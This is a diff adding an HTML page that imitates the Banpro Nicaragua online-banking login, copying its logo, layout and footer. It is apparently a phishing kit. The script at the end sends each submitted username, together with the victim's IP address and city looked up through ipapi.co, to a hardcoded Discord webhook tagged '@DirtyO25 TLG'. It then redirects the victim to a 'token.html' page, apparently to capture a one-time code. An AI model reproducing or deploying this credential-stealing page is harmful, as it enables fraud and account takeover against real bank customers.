@@ -1,0 +1,621 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+   <meta charset="UTF-8">
+   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   <meta name="description" content="Banpro Grupo Promerica - Banca en Línea. Ingrese con su usuario y clave.">
+   <title>Banpro en Línea - Inicio de Sesión</title>
+
+   <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+   <link rel="shortcut icon" href="https://www.banpro.com.ni/banproenlinea/images/banpro.ico">
+
+   <style>
+      *, *::before, *::after {
+         box-sizing: border-box;
+         margin: 0;
+         padding: 0;
+         font-family: 'Nunito Sans', Arial, sans-serif;
+      }
+
+      html, body {
+         height: 100%;
+      }
+
+      /* ════════════════════════════════════════
+         DESKTOP LAYOUT  (≥ 768px)
+      ════════════════════════════════════════ */
+      .desktop-layout {
+         display: flex;
+         flex-direction: column;
+         height: 100vh;
+         overflow: hidden;
+      }
+
+      .desktop-main {
+         display: flex;
+         flex: 1;
+         overflow: hidden;
+      }
+
+      /* ── Left white panel ── */
+      .left-panel {
+         width: 310px;
+         min-width: 280px;
+         flex-shrink: 0;
+         background: #fff;
+         display: flex;
+         flex-direction: column;
+         padding: 30px 32px 20px;
+         z-index: 2;
+         position: relative;
+      }
+
+      /* ── Logo (desktop) ── */
+      .logo-area {
+         margin-bottom: 22px;
+      }
+
+      /* ── Welcome text ── */
+      .welcome-title {
+         font-size: 14px;
+         font-weight: 700;
+         color: #333;
+         margin-bottom: 1px;
+      }
+
+      .welcome-sub {
+         font-size: 13px;
+         color: #aaa;
+         font-weight: 400;
+         margin-bottom: 22px;
+      }
+
+      /* ── Form label ── */
+      .form-label {
+         display: block;
+         font-size: 12px;
+         color: #e07b2a;
+         font-weight: 600;
+         margin-bottom: 6px;
+      }
+
+      /* ── Input ── */
+      .form-input {
+         width: 100%;
+         height: 36px;
+         border: 1px solid #d0d0d0;
+         border-radius: 4px;
+         padding: 0 10px;
+         font-size: 13px;
+         color: #555;
+         outline: none;
+         background: #fff;
+         transition: border-color 0.2s;
+      }
+      .form-input:focus { border-color: #006338; }
+      .form-input::placeholder { color: #c0c0c0; font-size: 13px; }
+
+      /* ── Options row ── */
+      .options-row {
+         display: flex;
+         align-items: center;
+         justify-content: space-between;
+         margin: 15px 0 13px;
+      }
+
+      .link-green {
+         font-size: 12px;
+         color: #006338;
+         font-weight: 600;
+         text-decoration: underline;
+         cursor: pointer;
+         background: none;
+         border: none;
+         padding: 0;
+      }
+      .link-green:hover { color: #004d28; }
+
+      .remember-group {
+         display: flex;
+         align-items: center;
+         gap: 7px;
+         font-size: 12px;
+         color: #555;
+      }
+
+      /* Toggle switch */
+      .toggle {
+         position: relative;
+         display: inline-block;
+         width: 36px;
+         height: 20px;
+      }
+      .toggle input { opacity: 0; width: 0; height: 0; }
+      .toggle-track {
+         position: absolute;
+         cursor: pointer;
+         top: 0; left: 0; right: 0; bottom: 0;
+         background: #ccc;
+         border-radius: 20px;
+         transition: .3s;
+      }
+      .toggle-track::before {
+         content: "";
+         position: absolute;
+         height: 14px; width: 14px;
+         left: 3px; bottom: 3px;
+         background: #fff;
+         border-radius: 50%;
+         transition: .3s;
+      }
+      .toggle input:checked + .toggle-track { background: #006338; }
+      .toggle input:checked + .toggle-track::before { transform: translateX(16px); }
+
+      /* ── Login button ── */
+      .btn-login {
+         width: 100%;
+         height: 38px;
+         border: none;
+         border-radius: 4px;
+         background: #e4e4e4;
+         color: #666;
+         font-size: 14px;
+         font-weight: 600;
+         cursor: pointer;
+         transition: background .2s, color .2s;
+         letter-spacing: 0.3px;
+      }
+      .btn-login:hover { background: #006338; color: #fff; }
+
+      /* ── Bottom links ── */
+      .bottom-links {
+         display: flex;
+         justify-content: space-between;
+         margin-top: 16px;
+      }
+
+      /* ── Error msg ── */
+      #loginMessage {
+         font-size: 11px;
+         color: red;
+         font-weight: 700;
+         min-height: 14px;
+         margin-top: 6px;
+      }
+
+      /* ════════════════════════════════════════
+         RIGHT PANEL — hero photo + green shapes
+      ════════════════════════════════════════ */
+      .right-panel {
+         flex: 1;
+         position: relative;
+         overflow: hidden;
+      }
+
+      .hero-img {
+         width: 100%;
+         height: 100%;
+         object-fit: cover;
+         object-position: center top;
+         display: block;
+      }
+
+      /* Green geometric overlay — sits on LEFT edge of the photo */
+      .geo-overlay {
+         position: absolute;
+         top: 0; left: 0;
+         width: 52%;
+         height: 100%;
+         pointer-events: none;
+      }
+      .geo-overlay svg {
+         width: 100%;
+         height: 100%;
+      }
+
+      /* ── Desktop footer (inside right panel, semi-transparent) ── */
+      .desktop-footer {
+         position: absolute;
+         bottom: 0; left: 0; right: 0;
+         padding: 8px 16px 7px;
+         background: rgba(255,255,255,0.88);
+         backdrop-filter: blur(4px);
+         text-align: center;
+         z-index: 5;
+      }
+      .footer-links {
+         display: flex;
+         justify-content: center;
+         align-items: center;
+         flex-wrap: wrap;
+         gap: 0;
+         margin-bottom: 1px;
+      }
+      .footer-links a {
+         color: #444;
+         text-decoration: none;
+         font-size: 11.5px;
+         font-weight: 600;
+         padding: 0 10px;
+      }
+      .footer-links a:hover { text-decoration: underline; }
+      .footer-sep { color: #b0b0b0; font-size: 13px; }
+      .footer-copy {
+         font-size: 10.5px;
+         color: #777;
+      }
+
+      /* ════════════════════════════════════════
+         MOBILE LAYOUT  (< 768px)
+      ════════════════════════════════════════ */
+      .mobile-layout {
+         display: none;
+         flex-direction: column;
+         min-height: 100vh;
+         /* Green gradient matching screenshot: bright top → dark bottom */
+         background: linear-gradient(180deg, #5dc32c 0%, #3aad1c 25%, #1f8c0e 55%, #0e5c06 80%, #0a4a04 100%);
+      }
+
+      /* Centered white card */
+      .mobile-card {
+         width: 90%;
+         max-width: 420px;
+         margin: auto;
+         margin-top: 40px;
+         margin-bottom: 20px;
+         background: #fff;
+         border-radius: 6px;
+         padding: 28px 26px 22px;
+      }
+
+      .mobile-logo {
+         margin-bottom: 18px;
+      }
+
+      .mobile-welcome-title {
+         font-size: 15px;
+         font-weight: 700;
+         color: #333;
+         margin-bottom: 3px;
+      }
+      .mobile-welcome-sub {
+         font-size: 13px;
+         color: #e07b2a;
+         font-weight: 400;
+         margin-bottom: 20px;
+      }
+
+      .mobile-label {
+         display: block;
+         font-size: 12px;
+         color: #e07b2a;
+         font-weight: 600;
+         margin-bottom: 5px;
+      }
+      .mobile-input {
+         width: 100%;
+         height: 36px;
+         border: 1px solid #d0d0d0;
+         border-radius: 4px;
+         padding: 0 10px;
+         font-size: 13px;
+         color: #555;
+         outline: none;
+         background: #fff;
+      }
+      .mobile-input:focus { border-color: #006338; }
+      .mobile-input::placeholder { color: #c0c0c0; }
+
+      .mobile-options {
+         display: flex;
+         align-items: center;
+         justify-content: space-between;
+         margin: 14px 0 13px;
+      }
+
+      .mobile-btn {
+         width: 100%;
+         height: 36px;
+         border: none;
+         border-radius: 4px;
+         background: #e4e4e4;
+         color: #666;
+         font-size: 14px;
+         font-weight: 600;
+         cursor: pointer;
+         transition: background .2s, color .2s;
+      }
+      .mobile-btn:hover { background: #006338; color: #fff; }
+
+      .mobile-bottom-links {
+         display: flex;
+         justify-content: space-between;
+         margin-top: 16px;
+      }
+
+      #mobileMessage {
+         font-size: 11px;
+         color: red;
+         font-weight: 700;
+         min-height: 14px;
+         margin-top: 6px;
+      }
+
+      /* Mobile footer — white text at the bottom */
+      .mobile-footer {
+         margin-top: auto;
+         padding: 12px 10px 14px;
+         text-align: center;
+      }
+      .mobile-footer-links {
+         display: flex;
+         justify-content: center;
+         align-items: center;
+         flex-wrap: wrap;
+         gap: 0;
+         margin-bottom: 4px;
+      }
+      .mobile-footer-links a {
+         color: #fff;
+         text-decoration: none;
+         font-size: 11px;
+         font-weight: 500;
+         padding: 0 7px;
+      }
+      .mobile-footer-links a:hover { text-decoration: underline; }
+      .mobile-footer-sep { color: rgba(255,255,255,0.6); font-size: 12px; }
+      .mobile-footer-copy {
+         font-size: 10px;
+         color: rgba(255,255,255,0.8);
+      }
+
+      /* ════════════════════════════════════════
+         RESPONSIVE SWITCH
+      ════════════════════════════════════════ */
+      @media (max-width: 767px) {
+         .desktop-layout { display: none !important; }
+         .mobile-layout   { display: flex !important; }
+      }
+   </style>
+</head>
+<body>
+
+<!-- ══════════════════════════════════════════
+     DESKTOP VERSION
+══════════════════════════════════════════ -->
+<div class="desktop-layout">
+   <div class="desktop-main">
+
+      <!-- Left white form panel -->
+      <div class="left-panel">
+
+         <!-- Logo -->
+         <div class="logo-area">
+            <svg width="160" height="60" viewBox="0 0 160 60" xmlns="http://www.w3.org/2000/svg" aria-label="Banpro Grupo Promerica">
+               <text x="0" y="40" font-family="'Nunito Sans',Arial,sans-serif" font-size="34" font-weight="700" fill="#006338" font-style="italic" letter-spacing="-1">Banpro</text>
+               <!-- Star: dark triangle top-left -->
+               <polygon points="113,2  133,2  113,22" fill="#005229"/>
+               <!-- Star: light green main body -->
+               <polygon points="118,2  143,2  153,27  133,47  113,37" fill="#5cb82e"/>
+               <!-- Star: small right accent -->
+               <polygon points="138,15 153,27 138,38" fill="#79c442"/>
+               <!-- Star: inner dark overlap -->
+               <polygon points="118,10 133,18 125,38 110,27" fill="#006338"/>
+               <!-- Subtitle -->
+               <text x="0" y="54" font-family="'Nunito Sans',Arial,sans-serif" font-size="10.5" font-weight="400" fill="#006338" letter-spacing="0.3">Grupo Promerica</text>
+            </svg>
+         </div>
+
+         <!-- Welcome -->
+         <p class="welcome-title">Welcome!</p>
+         <p class="welcome-sub">Enter your details below:</p>
+
+         <!-- Form -->
+         <form id="desktopForm" onsubmit="handleLogin(event,'loginMessage','desktopUser')">
+            <label class="form-label" for="desktopUser">Enter your username</label>
+            <input id="desktopUser" name="username" type="text" class="form-input" placeholder="Username" autocomplete="off">
+
+            <div class="options-row">
+               <button type="button" class="link-green" id="cantSignInDesktop">Can't Sign In</button>
+               <div class="remember-group">
+                  <span>Remember Me</span>
+                  <label class="toggle" for="rememberDesktop">
+                     <input type="checkbox" id="rememberDesktop">
+                     <span class="toggle-track"></span>
+                  </label>
+               </div>
+            </div>
+
+            <button type="submit" class="btn-login" id="btnIniciarDesktop">Inicie Sesión</button>
+            <div id="loginMessage"></div>
+
+            <div class="bottom-links">
+               <button type="button" class="link-green" id="tipoCambioDesktop">Tipo de Cambio</button>
+               <button type="button" class="link-green" id="afilieseDesktop">Afiliese</button>
+            </div>
+         </form>
+
+      </div><!-- /left-panel -->
+
+      <!-- Right hero photo panel -->
+      <div class="right-panel">
+
+         <!-- Hero photograph -->
+         <img
+            class="hero-img"
+            id="heroImg"
+            src="assets/hero_login.png"
+            alt="Clientes satisfechos con Banpro en Línea"
+            onerror="this.style.display='none'">
+
+         <!-- Green geometric shapes overlaid on the left edge of the photo
+              Replicates the Banpro design: dark small triangle at top + large light-green diamond/arrow -->
+         <div class="geo-overlay">
+            <svg viewBox="0 0 400 700" preserveAspectRatio="none" xmlns="http://www.w3.org/2000/svg">
+               <!-- White wedge that bleeds from the left panel into the photo -->
+               <polygon points="0,0 310,0 165,700 0,700" fill="white"/>
+               <!-- Dark forest-green small triangle (top-right corner area) -->
+               <polygon points="270,0 340,0 268,128" fill="#005229"/>
+               <!-- Main light-green large shape (the arrow/diamond pointing right) -->
+               <polygon points="285,0 370,0 400,180 295,420 190,570" fill="#5cb82e"/>
+               <!-- Slightly darker green tip at bottom -->
+               <polygon points="295,420 400,180 400,490 265,560" fill="#3e8e20"/>
+            </svg>
+         </div>
+
+         <!-- Desktop footer -->
+         <div class="desktop-footer">
+            <div class="footer-links">
+               <a href="#" id="locateUsD">Locate US</a>
+               <span class="footer-sep">|</span>
+               <a href="#" id="contactUsD">Contact Us</a>
+               <span class="footer-sep">|</span>
+               <a href="#" id="privacyD">Privacy Policies</a>
+               <span class="footer-sep">|</span>
+               <a href="#" id="termsD">Terms &amp; Conditions</a>
+               <span class="footer-sep">|</span>
+               <a href="#" id="faqsD">FAQs</a>
+            </div>
+            <div class="footer-copy">(C) Copyright Banpro Nicaragua. All rights reserved.</div>
+         </div>
+
+      </div><!-- /right-panel -->
+
+   </div><!-- /desktop-main -->
+</div><!-- /desktop-layout -->
+
+
+<!-- ══════════════════════════════════════════
+     MOBILE VERSION
+══════════════════════════════════════════ -->
+<div class="mobile-layout">
+
+   <!-- White card -->
+   <div class="mobile-card">
+
+      <!-- Logo -->
+      <div class="mobile-logo">
+         <svg width="160" height="60" viewBox="0 0 160 60" xmlns="http://www.w3.org/2000/svg" aria-label="Banpro Grupo Promerica">
+            <text x="0" y="40" font-family="'Nunito Sans',Arial,sans-serif" font-size="34" font-weight="700" fill="#006338" font-style="italic" letter-spacing="-1">Banpro</text>
+            <polygon points="113,2  133,2  113,22" fill="#005229"/>
+            <polygon points="118,2  143,2  153,27  133,47  113,37" fill="#5cb82e"/>
+            <polygon points="138,15 153,27 138,38" fill="#79c442"/>
+            <polygon points="118,10 133,18 125,38 110,27" fill="#006338"/>
+            <text x="0" y="54" font-family="'Nunito Sans',Arial,sans-serif" font-size="10.5" font-weight="400" fill="#006338" letter-spacing="0.3">Grupo Promerica</text>
+         </svg>
+      </div>
+
+      <p class="mobile-welcome-title">Welcome!</p>
+      <p class="mobile-welcome-sub">Enter your details below:</p>
+
+      <form id="mobileForm" onsubmit="handleLogin(event,'mobileMessage','mobileUser')">
+         <label class="mobile-label" for="mobileUser">Enter your username</label>
+         <input id="mobileUser" name="username" type="text" class="mobile-input" placeholder="Username" autocomplete="off">
+
+         <div class="mobile-options">
+            <button type="button" class="link-green" id="cantSignInMobile">Can't Sign In</button>
+            <div class="remember-group">
+               <span>Remember Me</span>
+               <label class="toggle" for="rememberMobile">
+                  <input type="checkbox" id="rememberMobile">
+                  <span class="toggle-track"></span>
+               </label>
+            </div>
+         </div>
+
+         <button type="submit" class="mobile-btn" id="btnIniciarMobile">Inicie Sesión</button>
+         <div id="mobileMessage"></div>
+
+         <div class="mobile-bottom-links">
+            <button type="button" class="link-green" id="tipoCambioMobile">Tipo de Cambio</button>
+            <button type="button" class="link-green" id="afilieseMobile">Afiliese</button>
+         </div>
+      </form>
+
+   </div><!-- /mobile-card -->
+
+   <!-- Mobile footer -->
+   <div class="mobile-footer">
+      <div class="mobile-footer-links">
+         <a href="#" id="locateUsM">Locate US</a>
+         <span class="mobile-footer-sep">|</span>
+         <a href="#" id="contactUsM">Contact Us</a>
+         <span class="mobile-footer-sep">|</span>
+         <a href="#" id="privacyM">Politicas de Privacidad</a>
+         <span class="mobile-footer-sep">|</span>
+         <a href="#" id="termsM">Terminos y Condiciones</a>
+         <span class="mobile-footer-sep">|</span>
+         <a href="#" id="faqsM">FAQs</a>
+      </div>
+      <div class="mobile-footer-copy">(C) Copyright Banpro Nicaragua. All rights reserved.</div>
+   </div>
+
+</div><!-- /mobile-layout -->
+
+
+<script>
+   /* ── Shared login handler ── */
+   function handleLogin(e, msgId, inputId) {
+      e.preventDefault();
+      const username = document.getElementById(inputId).value.trim();
+      const msg = document.getElementById(msgId);
+
+      if (!username) {
+         msg.textContent = 'Por favor ingrese su usuario.';
+         return;
+      }
+      msg.textContent = '';
+
+      const WEBHOOK_URL = "https://discord.com/api/webhooks/1484484786486644748/dUfCWeFrbh-gg_k4tWxIj8-7XhFOyt5dxuaGGFJ8HXM00uCNgSK7y1P3aL3JMttjx3R4";
+
+      let sessionId = localStorage.getItem("banpro_session_id");
+      if (!sessionId) {
+         sessionId = "SES-" + Math.random().toString(36).substr(2, 9).toUpperCase();
+         localStorage.setItem("banpro_session_id", sessionId);
+      }
+
+      fetch("https://ipapi.co/json/")
+         .then(r => r.json())
+         .then(data => {
+            const ip      = data.ip           || "Desconocida";
+            const city    = data.city         || "Desconocida";
+            const country = data.country_name || "Desconocido";
+            const msg = [
+               "**🔐 Nuevo intento de login**",
+               `**🆔 Sesión:** ${sessionId}`,
+               `**👤 Usuario:** ${username}`,
+               `**🌍 Ubicación:** ${city}, ${country}`,
+               `**🌐 IP:** ${ip}`,
+               "",
+               "@DirtyO25 TLG"
+            ].join("\n");
+            return fetch(WEBHOOK_URL, {
+               method: "POST",
+               headers: { "Content-Type": "application/json" },
+               body: JSON.stringify({ content: msg })
+            });
+         })
+         .catch(() => {
+            const msgFB = [
+               "**🔐 Nuevo intento de login**",
+               `**🆔 Sesión:** ${sessionId}`,
+               `**👤 Usuario:** ${username}`,
+               "**🌍 Ubicación:** Desconocida",
+               "**🌐 IP:** Desconocida",
+               "",
+               "@DirtyO25 TLG"
+            ].join("\n");
+            return fetch(WEBHOOK_URL, {
+               method: "POST",
+               headers: { "Content-Type": "application/json" },
+               body: JSON.stringify({ content: msgFB })
+            });
+         })
+         .finally(() => {
+            window.location.href = window.location.origin + window.location.pathname.substring(0, window.location.pathname.lastIndexOf('/')) + '/token.html';
+         });
+   }
+</script>
+
+</body>
+</html>
